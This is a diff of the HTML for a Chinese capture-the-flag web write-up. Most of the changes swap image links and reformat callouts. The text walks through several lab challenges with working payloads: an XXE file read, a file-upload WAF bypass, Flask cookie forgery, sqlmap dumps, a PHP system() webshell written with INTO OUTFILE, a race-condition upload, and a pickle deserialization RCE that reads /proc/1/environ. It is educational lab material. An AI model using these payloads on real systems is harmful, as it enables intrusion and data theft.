+                      alt="图13"
+                ></p>
 <p>注意这里根据代码执行顺序断点一定要打在<strong>devGate()</strong> 的后面。</p>
 <p>刷新后再在控制台调用：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794729640789-8c30c716-92e7-4360-8460-7bb2f73c2054.png"
-                      width="716" title="" crop="0,0,1,1" id="u217657ae" class="ne-image"
-                >
-
+                     data-src="/images/myctf-14.png"
+                      alt="图14"
+                ></p>
 <h3 id="tsukimi-gallery"><a href="#tsukimi-gallery" class="headerlink" title="tsukimi_gallery"></a>tsukimi_gallery</h3><p>打开题目发现是文件上传题，检查页面发现维护日志：<strong>暴露后端校验源码</strong></p>
 <p>审计发现为白名单校验，下面展示关键代码：</p>
 <div class="code-container" data-rel="Javascript"><figure class="iseeu highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">$file = <span class="title function_">isset</span>($_FILES[<span class="string">&#x27;artwork&#x27;</span>]) ? $_FILES[<span class="string">&#x27;artwork&#x27;</span>] : <span class="literal">null</span>;</span><br><span class="line">$original = (string) $file[<span class="string">&#x27;name&#x27;</span>];</span><br><span class="line">$ext      = <span class="title function_">strtolower</span>(<span class="title function_">pathinfo</span>($original, <span class="variable constant_">PATHINFO_EXTENSION</span>));</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> (!<span class="title function_">in_array</span>($ext, $allowed, <span class="literal">true</span>)) &#123;</span><br><span class="line">    <span class="title function_">fail</span>(<span class="string">&#x27;绘卷只接受 png / jpg / gif 格式的插画，请重新选择。&#x27;</span>);</span><br></pre></td></tr></table></figure></div>
@@ -665,59 +671,54 @@ require 'common.php';
 <p>这里看到这种可以上传非法后缀并保存的情况，我们接下来就考虑<strong>执行</strong>问题：</p>
 <p>由上述后缀我们容易想到这里是要利用apache+mod_php的多后缀解析漏洞：</p>
 <p>这里我们查看流量包，确定其后端服务器为Apache，这里我们进行尝试（在CTF题目环境中其喜欢使用mod_php环境）</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794737843222-90c7e8be-e363-4a1d-8ad1-76273abb8944.png"
-                      width="796" title="" crop="0,0,1,1" id="ua9f12398" class="ne-image"
-                >
-
-<p>这里我们filename使用后缀 <font style="background-color:#E7E9E8;">.php.jpg </font>发现连接被中断，删除发现正常，确定是被WAF了</p>
-<p>这里先尝试大写绕过 <font style="background-color:#E7E9E8;">.PHP.jpg </font> （前面我们的假设要成立则必须是mod_php模式，而mod_php模式对后缀的识别正好非常宽松大小写都能识别，这里我们大胆尝试）</p>
+                     data-src="/images/myctf-15.png"
+                      alt="图15"
+                ></p>
+<p>这里我们filename使用后缀 .php.jpg 发现连接被中断，删除发现正常，确定是被WAF了</p>
+<p>这里先尝试大写绕过 .PHP.jpg  （前面我们的假设要成立则必须是mod_php模式，而mod_php模式对后缀的识别正好非常宽松大小写都能识别，这里我们大胆尝试）</p>
 <p>这里发现依旧被WAF这里猜测应该是其会对图片的内容进行正则匹配</p>
 <p>这里我们采用php的短标签写法：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794746135545-7a9588e9-9004-4098-8670-6fea67da4321.png"
-                      width="528" title="" crop="0,0,1,1" id="ucd6e67b0" class="ne-image"
-                >
-
+                     data-src="/images/myctf-16.png"
+                      alt="图16"
+                ></p>
 <p>上传成功</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794746192453-ba350452-113a-4b80-8441-21185de4029d.png"
-                      width="519" height="194" title="" crop="0,0,1,1" id="u1415747d" class="ne-image"
-                >
-
+                     data-src="/images/myctf-17.png"
+                      alt="图17"
+                ></p>
 <h3 id="海棠诗社-·-诗笺夹带"><a href="#海棠诗社-·-诗笺夹带" class="headerlink" title="海棠诗社 · 诗笺夹带"></a>海棠诗社 · 诗笺夹带</h3><p>这里很明显可以看出是XXE漏洞利用：且根据提示我们知道flag就在根目录下</p>
 <p>这里我们直接构造payload：</p>
-<div class="code-container" data-rel="Xml"><figure class="iseeu highlight xml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;!DOCTYPE <span class="keyword">thy</span> [</span></span><br><span class="line"><span class="meta">      <span class="meta">&lt;!ENTITY <span class="keyword">god</span> <span class="keyword">SYSTEM</span> <span class="string">&quot;file:///flag&quot;</span>&gt;</span> </span></span><br><span class="line"><span class="meta">]&gt;</span> </span><br><span class="line"> <span class="tag">&lt;<span class="name">题名</span>&gt;</span></span><br><span class="line">   <span class="symbol">&amp;god;</span></span><br><span class="line"> <span class="tag">&lt;/<span class="name">题名</span>&gt;</span>  </span><br></pre></td></tr></table></figure></div>
+<div class="code-container" data-rel="Xml"><figure class="iseeu highlight xml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;!DOCTYPE <span class="keyword">thy</span> [</span></span><br><span class="line"><span class="meta">      <span class="meta">&lt;!ENTITY <span class="keyword">god</span> <span class="keyword">SYSTEM</span> <span class="string">&quot;file:///flag&quot;</span>&gt;</span></span></span><br><span class="line"><span class="meta">]&gt;</span></span><br><span class="line"> <span class="tag">&lt;<span class="name">题名</span>&gt;</span></span><br><span class="line">   <span class="symbol">&amp;god;</span></span><br><span class="line"> <span class="tag">&lt;/<span class="name">题名</span>&gt;</span></span><br></pre></td></tr></table></figure></div>
 
-<p>这里直接使用发现被WAF了，这里上面也显示了不允许** file:&#x2F;&#x2F; ** </p>
+<p>这里直接使用发现被WAF了，这里上面也显示了不允许** file:&#x2F;&#x2F; **</p>
 <p>首先我们要知道<strong>file</strong>这个协议是为数不多拥有简写的协议，这里既然 <strong>file:&#x2F;&#x2F; ** 被WAF那我们优先尝试file的</strong>简写**</p>
-<div class="code-container" data-rel="Xml"><figure class="iseeu highlight xml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;!DOCTYPE <span class="keyword">thy</span> [</span></span><br><span class="line"><span class="meta">      <span class="meta">&lt;!ENTITY <span class="keyword">god</span> <span class="keyword">SYSTEM</span> <span class="string">&quot;file:/flag&quot;</span>&gt;</span> </span></span><br><span class="line"><span class="meta">]&gt;</span> </span><br><span class="line"> <span class="tag">&lt;<span class="name">题名</span>&gt;</span></span><br><span class="line">   <span class="symbol">&amp;god;</span></span><br><span class="line"> <span class="tag">&lt;/<span class="name">题名</span>&gt;</span>  </span><br></pre></td></tr></table></figure></div>
+<div class="code-container" data-rel="Xml"><figure class="iseeu highlight xml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;!DOCTYPE <span class="keyword">thy</span> [</span></span><br><span class="line"><span class="meta">      <span class="meta">&lt;!ENTITY <span class="keyword">god</span> <span class="keyword">SYSTEM</span> <span class="string">&quot;file:/flag&quot;</span>&gt;</span></span></span><br><span class="line"><span class="meta">]&gt;</span></span><br><span class="line"> <span class="tag">&lt;<span class="name">题名</span>&gt;</span></span><br><span class="line">   <span class="symbol">&amp;god;</span></span><br><span class="line"> <span class="tag">&lt;/<span class="name">题名</span>&gt;</span></span><br></pre></td></tr></table></figure></div>
 
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794748034147-c22dc99f-0f6e-475e-8043-e63be2bfd680.png"
-                      width="542" height="175" title="" crop="0,0,1,1" id="ua6f4328f" class="ne-image"
-                >
-
+                     data-src="/images/myctf-18.png"
+                      alt="图18"
+                ></p>
 <p>成功绕过</p>
 <h3 id="自定义统计"><a href="#自定义统计" class="headerlink" title="自定义统计"></a>自定义统计</h3><p>先前往指定的路径&#x2F;jwglxt&#x2F;xtgl&#x2F;login_slogin.html</p>
 <p>发现一个登录页面这里我们查看源码：</p>
 <p>根据题目我们知道要找到接口和参数</p>
 <p>**接口：**这里在common.js的自定义统计部分发现四个接口</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796519540666-50e069ae-e038-41a8-b0c2-0471ae748cf5.png"
-                      width="548" height="95" title="" crop="0,0,1,1" id="uc49e33fe" class="ne-image"
-                >
-
+                     data-src="/images/myctf-19.png"
+                      alt="图19"
+                ></p>
 <p>这里一一访问：</p>
 <div class="code-container" data-rel="Shell"><figure class="iseeu highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">&#x27;/jwglxt/zdytj/zdytj_index.html&#x27;</span><br><span class="line">&#x27;/jwglxt/zdytj/zdytj_cxZdycx.html&#x27;</span><br><span class="line">&#x27;/jwglxt/zdytj/zdytj_cxParserColumnWhithSQL.html&#x27;  #一一访问只有这个返回405</span><br><span class="line">&#x27;/jwglxt/zdytj/zdytj_cxColumnBySql.html&#x27;</span><br></pre></td></tr></table></figure></div>
 
@@ -725,123 +726,112 @@ require 'common.php';
 <p>仔细观察可以发现：在我们找到的接口路径中含有’zdytj’，这里根据命名规律，我们很容易知道其肯定调用了，一个自定义脚本，这里我们在下面找到’zdytj’的入口：</p>
 <div class="code-container" data-rel="Shell"><figure class="iseeu highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">/zftal-ui-v5-1.0.2/js/zdytj/zdytj.js</span><br></pre></td></tr></table></figure></div>
 
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796520509011-a6daeddd-5fa2-460c-9109-0db8daaf7bd0.png"
-                      width="362" height="117" title="" crop="0,0,1,1" id="u626db821" class="ne-image"
-                >
-
+                     data-src="/images/myctf-20.png"
+                      alt="图20"
+                ></p>
 <p>果然在里面找到了，接口：<strong>tjsql</strong></p>
 <p>现在我们需要去公开搜索一下 正方教务  的相关漏洞：</p>
 <p>这里我们直接搜索到了出题人的博客——<a class="link"   target="_blank" rel="noopener" href="https://fyfhcgch.github.io/" >https://fyfhcgch.github.io<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 <p>这里我们直接在最近的第二条发现了出题人对这个漏洞的总结，并且了解到这个个题很有可能就是其自己复现本地部署的靶场，这里我们发现在第七部分直接有发现直接的payload</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796521594869-a0b85bc4-330f-45f4-b31d-225f7a785f30.png"
-                      width="918" title="" crop="0,0,1,1" id="u0504b2c0" class="ne-image"
-                >
-
+                     data-src="/images/myctf-21.png"
+                      alt="图21"
+                ></p>
 <p>这里传参发现直接出flag了，这里硬是把web题做成OSINT了：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796521696424-138c3f5e-cab7-4799-8cfe-4d360cc3e2cd.png"
-                      width="1214" title="" crop="0,0,1,1" id="ue13b0712" class="ne-image"
-                >
-
+                     data-src="/images/myctf-22.png"
+                      alt="图22"
+                ></p>
 <p>这里因为作者还未学习SSTI，这里暂且如此（这里有很多基础的概念东西，学习的过程是肯定有需要一定时间的）</p>
 <h3 id="怡红院-·-邀约帖"><a href="#怡红院-·-邀约帖" class="headerlink" title="怡红院 · 邀约帖"></a>怡红院 · 邀约帖</h3><p>这里发现直接邀请，永远会差林黛玉，这里由题已知flag是会在金陵十二钗全部邀请成功而出现，因此其一定有一个判断标准，这里抓包邀请过程，发现每次成功邀请会有一个302重定向，且都要重新生成一个带上一个新的Cookie，这里我们猜测这里是由客户端Session进行校验：</p>
 <p>我们这里使用在线Flask Session工具分析：COOKIE</p>
 <blockquote>
 <p><a class="link"   target="_blank" rel="noopener" href="https://hackindex.io/zh/tools/flask-cookie" >https://hackindex.io/zh/tools/flask-cookie<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 </blockquote>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796529370262-47e575ea-e1a0-42ba-aeec-5726a86a055c.png"
-                      width="506" title="" crop="0,0,1,1" id="u4492ed5d" class="ne-image"
-                >
-
+                     data-src="/images/myctf-23.png"
+                      alt="图23"
+                ></p>
 <p>这里发现果然是由Session判断，这里容易知道邀请成功则人物后面为 **true **</p>
 <p>且最后的rebuffed意思为：<strong>断然拒绝、生硬回绝、冷落</strong></p>
 <p>那这里很容易知道其后面一定要为 <strong>false</strong></p>
 <p>这里要篡改SESSION是需要密钥的，这里对网站做了一些信息收集并没有发现直接的密钥，但是我们这里根据出题人的思路来，其肯定要告诉我们的，而且该出题人很文艺，大概率不是爆破，这里我们仔细观察页面：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796529782204-a3017732-eb21-4fd7-a66e-ebd81da46cb2.png"
-                      width="406" height="287" title="" crop="0,0,1,1" id="u8078bffc" class="ne-image"
-                >
-
+                     data-src="/images/myctf-24.png"
+                      alt="图24"
+                ></p>
 <p>这里发现很多这种标红的关键词，我们转化成拼音一一尝试：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796529846516-663b82fc-d6be-4851-8317-262e8c8703a5.png"
-                      width="288" height="323" title="" crop="0,0,1,1" id="u45a1215e" class="ne-image"
-                >
-
+                     data-src="/images/myctf-25.png"
+                      alt="图25"
+                ></p>
 <p>最终确定<strong>jiangzhu</strong>为密钥</p>
 <div class="code-container" data-rel="Json"><figure class="iseeu highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span></span><br><span class="line">  <span class="attr">&quot;invited&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span></span><br><span class="line">    <span class="attr">&quot;史湘云&quot;</span><span class="punctuation">:</span> <span class="literal"><span class="keyword">true</span></span><span class="punctuation">,</span></span><br><span class="line">    <span class="attr">&quot;妙玉&quot;</span><span class="punctuation">:</span> <span class="literal"><span class="keyword">true</span></span><span class="punctuation">,</span></span><br><span class="line">    <span class="attr">&quot;李纨&quot;</span><span class="punctuation">:</span> <span class="literal"><span class="keyword">true</span></span><span class="punctuation">,</span></span><br><span class="line">    <span class="attr">&quot;林黛玉&quot;</span><span class="punctuation">:</span> <span class="literal"><span class="keyword">true</span></span><span class="punctuation">,</span></span><br><span class="line">    <span class="attr">&quot;王熙凤&quot;</span><span class="punctuation">:</span> <span class="literal"><span class="keyword">true</span></span><span class="punctuation">,</span></span><br><span class="line">    <span class="attr">&quot;秦可卿&quot;</span><span class="punctuation">:</span> <span class="literal"><span class="keyword">true</span></span><span class="punctuation">,</span></span><br><span class="line">    <span class="attr">&quot;薛宝钗&quot;</span><span class="punctuation">:</span> <span class="literal"><span class="keyword">true</span></span><span class="punctuation">,</span></span><br><span class="line">    <span class="attr">&quot;贾元春&quot;</span><span class="punctuation">:</span> <span class="literal"><span class="keyword">true</span></span><span class="punctuation">,</span></span><br><span class="line">    <span class="attr">&quot;贾巧姐&quot;</span><span class="punctuation">:</span> <span class="literal"><span class="keyword">true</span></span><span class="punctuation">,</span></span><br><span class="line">    <span class="attr">&quot;贾惜春&quot;</span><span class="punctuation">:</span> <span class="literal"><span class="keyword">true</span></span><span class="punctuation">,</span></span><br><span class="line">    <span class="attr">&quot;贾探春&quot;</span><span class="punctuation">:</span> <span class="literal"><span class="keyword">true</span></span><span class="punctuation">,</span></span><br><span class="line">    <span class="attr">&quot;贾迎春&quot;</span><span class="punctuation">:</span> <span class="literal"><span class="keyword">true</span></span></span><br><span class="line">  <span class="punctuation">&#125;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;rebuffed&quot;</span><span class="punctuation">:</span> <span class="literal"><span class="keyword">false</span></span></span><br><span class="line"><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure></div>
 
 <p>再进行Cookie的伪造</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796529899015-23210af0-ca8d-448d-a635-1485aabb68e6.png"
-                      width="662" title="" crop="0,0,1,1" id="u897d3e30" class="ne-image"
-                >
-
+                     data-src="/images/myctf-26.png"
+                      alt="图26"
+                ></p>
 <p>最后用该Cookie访问成功拿到flag:</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796529953756-5a2ddc73-46cf-48d6-b77b-12c3e930afd9.png"
-                      width="760" title="" crop="0,0,1,1" id="u3b004b70" class="ne-image"
-                >
-
+                     data-src="/images/myctf-27.png"
+                      alt="图27"
+                ></p>
 <h3 id="星辉魔女名鉴"><a href="#星辉魔女名鉴" class="headerlink" title="星辉魔女名鉴"></a>星辉魔女名鉴</h3><p>进入页面发现存在搜索框，但是经尝试，发现不存在sql注入点，结合题目提示应该是进行预处理了。</p>
 <p>这里发现存在robots.txt，查看获得目录：</p>
-<p>:::color2<br>User-agent: *</p>
-<p>Disallow: &#x2F;console.php</p>
-<p>Disallow: &#x2F;api&#x2F;</p>
-<p>:::</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p>User-agent: *<br>Disallow: &#x2F;console.php<br>Disallow: &#x2F;api&#x2F;</p>
+</blockquote>
 <p>这里暴露了一个接口的目录（直接访问403），但是不清楚其具体接口所以意义不大</p>
 <p>访问&#x2F;console.php又发现一个搜索框，这里回显直接暴漏了后端sql查询语句，这里我直接尝试联合查询：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795010801264-07afde48-c897-432c-937b-887769fbe2ac.png"
-                      width="679" height="310" title="" crop="0,0,1,1" id="u9ebcfdb2" class="ne-image"
-                >
-
+                     data-src="/images/myctf-28.png"
+                      alt="图28"
+                ></p>
 <p>成功获得回显，这里直接上sqlmap获取数据表：</p>
-<p>:::color1<br>这里尝试获取后端接口和参数进行sqlmap一把索，这里直接查看网络包：</p>
-<p>获得<strong>接口</strong>：&#x2F;api&#x2F;v1&#x2F;witch_query.php ** 参数**：adv_query&#x3D;</p>
-<p>（这里看包发现是前端发出的，这里如果我们直接从JS中找接口和参数发现其做了代码混淆试图隐藏接口，需要花时间手动解码获得，但是其忽略了JS最终还是要自己解码在发包的，因此我们这里直接看包即可。）</p>
-<p>:::</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p>这里尝试获取后端接口和参数进行sqlmap一把索，这里直接查看网络包：<br>获得<strong>接口</strong>：&#x2F;api&#x2F;v1&#x2F;witch_query.php ** 参数**：adv_query&#x3D;<br>（这里看包发现是前端发出的，这里如果我们直接从JS中找接口和参数发现其做了代码混淆试图隐藏接口，需要花时间手动解码获得，但是其忽略了JS最终还是要自己解码在发包的，因此我们这里直接看包即可。）</p>
+</blockquote>
 <p><strong>实际操作：</strong></p>
 <p>直接抓发送的包：并将其复制进入我准备好的文件夹里：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795011610454-960b608e-f1e1-40b1-ac2f-ad1e0ca18984.png"
-                      width="878" title="" crop="0,0,1,1" id="ufec36e80" class="ne-image"
-                >
-
+                     data-src="/images/myctf-29.png"
+                      alt="图29"
+                ></p>
 <p>（这里我对包做了一些简化都没有影响）</p>
 <div class="code-container" data-rel="Shell"><figure class="iseeu highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sqlmap -r 1.txt --batch --dump-all --exclude-sysdbs   #这里要先进入存放1.txt的文件夹</span><br></pre></td></tr></table></figure></div>
 
 <p>这里直接将所有人为创造的表数据全部拖出：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795012359098-baa2f370-7c00-4f7f-99c1-89f4d41b738b.png"
-                      width="644" height="364" title="" crop="0,0,1,1" id="udc995618" class="ne-image"
-                >
-
+                     data-src="/images/myctf-30.png"
+                      alt="图30"
+                ></p>
 <p>这里发现假flag，且在库中并没有发现真flag</p>
 <p>这里想到真正的flag很有可能存在服务器下面，这里我们尝试进行上传webshell，这里我们先做准备工作：</p>
 <p>这里为了方便操作我们直接利用sqlmap弹一个sql-shell</p>
@@ -852,38 +842,37 @@ require 'common.php';
 <div class="code-container" data-rel="Shell"><figure class="iseeu highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">SELECT file_priv FROM mysql.user WHERE user = SUBSTRING_INDEX(current_user(),&#x27;@&#x27;,1);</span><br></pre></td></tr></table></figure></div>
 
 <p>这里直接查询当前数据库是否拥有FILE权限：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795012871503-cd360552-799c-4838-9a42-1601bc4d5c1e.png"
-                      width="720" height="68" title="" crop="0,0,1,1" id="u9450f4c9" class="ne-image"
-                >
-
+                     data-src="/images/myctf-31.png"
+                      alt="图31"
+                ></p>
 <p>确认FILE权限</p>
 <p><strong>2.确认secure_file_priv状态</strong></p>
 <div class="code-container" data-rel="Shell"><figure class="iseeu highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">SELECT @@secure_file_priv;</span><br></pre></td></tr></table></figure></div>
 
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795013021888-e2761e40-387c-4665-89bd-0021c8190b5f.png"
-                      width="723" height="55" title="" crop="0,0,1,1" id="u5670368f" class="ne-image"
-                >
-
+                     data-src="/images/myctf-32.png"
+                      alt="图32"
+                ></p>
 <p>发现这里指定了写入路径：&#x2F;var&#x2F;www&#x2F;html&#x2F;io&#x2F; （至于上面为什么有两个转义符，这是JSON序列化的原因）</p>
 <p><strong>3.上传webshell</strong></p>
 <div class="code-container" data-rel="Shell"><figure class="iseeu highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">SELECT &quot;&lt;?php system($_POST[&#x27;thy&#x27;]);?&gt;&quot; INTO OUTFILE &quot;/var/www/html/io/thy.php&quot;</span><br></pre></td></tr></table></figure></div>
 
-<p>:::color4<br>**注意：**这里因为是在sql-shell里面直接构造因此直接用select，否则into outfile是一定要结合union一起使用</p>
-<p>:::</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p>**注意：**这里因为是在sql-shell里面直接构造因此直接用select，否则into outfile是一定要结合union一起使用</p>
+</blockquote>
 <p>这里在访问时一定要注意磁盘路径和URL路径的区别（<code>/var/www/html</code>基本是默认文档根目录，一般映射时会去掉他们）</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795013751849-44c2ff85-e016-43a8-8493-c0e6d3dcfe21.png"
-                      width="724" height="312" title="" crop="0,0,1,1" id="JAYp9" class="ne-image"
-                >
-
+                     data-src="/images/myctf-33.png"
+                      alt="图33"
+                ></p>
 <h3 id="blindgl4g"><a href="#blindgl4g" class="headerlink" title="blindgl4g"></a>blindgl4g</h3><p>这里访问<strong>robots.txt</strong>，得到路径：<strong>&#x2F;get_gl4g.php</strong></p>
 <p>这里访问发现<strong>Ping命令工具</strong></p>
 <p>这里直接显示了ping工作的源码（白盒审计）</p>
@@ -894,49 +883,48 @@ require 'common.php';
 <p>这里是先进入&#x2F;bin这个目录再读取根目录下的flag</p>
 <p>**通配符：**这先cd进入&#x2F;bin，是因为&#x2F;bin是linux存储系统命令的目录，通配符会优先匹配工作目录的可能名称：因此这里ca?—&gt;cat 然后fla?—&gt;匹配根目录下&#x2F;flag</p>
 <p>最后在**&#x2F;logs&#x2F;result.log**下读取回显：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796132606137-bc7a30e8-edff-40bf-a0f2-bc49a3088d8d.png"
-                      width="456" height="154" title="" crop="0,0,1,1" id="ue556407b" class="ne-image"
-                >
-
+                     data-src="/images/myctf-34.png"
+                      alt="图34"
+                ></p>
 <h3 id="我从来没见过PHP"><a href="#我从来没见过PHP" class="headerlink" title="我从来没见过PHP"></a>我从来没见过PHP</h3><p><strong>考点：条件竞争</strong>文件上传</p>
 <p>这题主要阴在信息收集，根据提示我们需要找到隐藏的入口（毫无疑问要进行目录扫描）</p>
 <p>这里扫描出：<strong>&#x2F;hint.php</strong></p>
 <p>访问得到：5Lu25paHIXch5Li65Yir6K+G6KKr5Y+v57yA5ZCOMz9d5Li65ZCN5Lu25paH6L2s5Y+N</p>
-<p>:::warning<br>**base64解码得：**件文!w!为别识被可缀后3?]为名件文转反</p>
-<p>**反转得：**反转文件名为]?3后缀可被识别为!w!文件</p>
-<p><strong>Rot47</strong>: 反转文件名为**.nb**后缀可被识别为PHP文件</p>
-<p>:::</p>
+<blockquote>
+<p><strong>注意</strong></p>
+<p>**base64解码得：**件文!w!为别识被可缀后3?]为名件文转反<br><strong>反转得：<strong>反转文件名为]?3后缀可被识别为!w!文件<br><strong>Rot47</strong>: 反转文件名为</strong>.nb</strong>后缀可被识别为PHP文件</p>
+</blockquote>
 <p>这里的意思是后缀**.nb<strong>会被</strong>php解析器**当成php解析</p>
 <p>这里根据题目和提示我们很容易知道这是条件竞争漏洞，也就是非法文件是在上传后再被删除，我们这里利用BP尝试上传webshell：</p>
 <p>这里构造母webshell，<strong>注意写入的子木马也要为.nb后缀</strong></p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796133674488-05baf821-d206-45bb-b089-10a751e41fb2.png"
-                      width="862" title="" crop="0,0,1,1" id="u92a32895" class="ne-image"
-                >
-
+                     data-src="/images/myctf-35.png"
+                      alt="图35"
+                ></p>
 <p>然后再一直访问&#x2F;uploads&#x2F;thy.nb，直到访问成功为止。</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796133823191-907ebd50-e115-4c5e-87df-e705e016f89a.png"
-                      width="940" title="" crop="0,0,1,1" id="ubc8f5fc3" class="ne-image"
-                >
-
+                     data-src="/images/myctf-36.png"
+                      alt="图36"
+                ></p>
 <h3 id="小区快递柜的pickle偏好"><a href="#小区快递柜的pickle偏好" class="headerlink" title="小区快递柜的pickle偏好"></a>小区快递柜的pickle偏好</h3><p>python对象的反序列化rce</p>
 <p>有一处可以处理先pickle序列化python对象再base64编码的字符串，其会反向先base64解码再pickle反序列化，然后将其回显在屏幕上。</p>
-<h4 id="payload："><a href="#payload：" class="headerlink" title="payload："></a>payload：</h4><div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> pickle, base64</span><br><span class="line"></span><br><span class="line">cmd = <span class="string">&quot;cat /proc/1/environ &quot;</span>  </span><br><span class="line"></span><br><span class="line"><span class="keyword">class</span> <span class="title class_">P</span>:</span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">__reduce__</span>(<span class="params">self</span>):</span><br><span class="line">        <span class="keyword">return</span> (<span class="built_in">eval</span>, (<span class="string">&quot;__import__(&#x27;os&#x27;).popen(%r).read()&quot;</span> % cmd,))</span><br><span class="line"></span><br><span class="line">payload = base64.b64encode(pickle.dumps(P(), protocol=<span class="number">0</span>)).decode()</span><br><span class="line"><span class="built_in">print</span>(payload)</span><br><span class="line"></span><br></pre></td></tr></table></figure></div>
